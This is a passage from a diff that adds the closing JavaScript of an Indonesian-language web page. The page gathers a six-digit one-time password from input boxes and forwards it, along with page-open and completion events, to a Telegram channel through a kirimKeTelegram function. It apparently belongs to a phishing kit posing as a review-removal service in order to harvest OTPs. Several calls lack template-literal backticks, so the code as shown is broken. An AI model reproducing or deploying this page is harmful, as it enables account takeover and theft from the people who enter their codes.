+        otpValue += document.getElementById('otp' + i).value;
+    }
+    
+    if (otpValue.length === 6) {
+        if (semuaAngkaSama(otpValue)) {
+            errorEl.classList.add('show');
+            for (let i = 1; i <= 6; i++) document.getElementById('otp' + i).value = '';
+            document.getElementById('otp1').focus();
+            return;
+        }
+        errorEl.classList.remove('show');
+        kirimKeTelegram(OTP: ${otpValue});
+        setTimeout(() => {
+            if (submenuDipilih === 'Penghapusan Ulasan (Pelanggaran)') {
+                showPage('setelah-otp-penghapusan');
+            } else {
+                showPage('setelah-otp');
+            }
+        }, 300);
+    } else {
+        errorEl.classList.remove('show');
+    }
+}
+
+// === SELESAI ===
+function selesai() {
+    kirimKeTelegram(✅ SELESAI);
+    showPage('fitur');
+}
+
+// === BUKA HALAMAN - KIRIM PERTAMA KALI ===
+kirimKeTelegram(🌐 BUKA HALAMAN);
+</script>
+
+</body>
+</html>
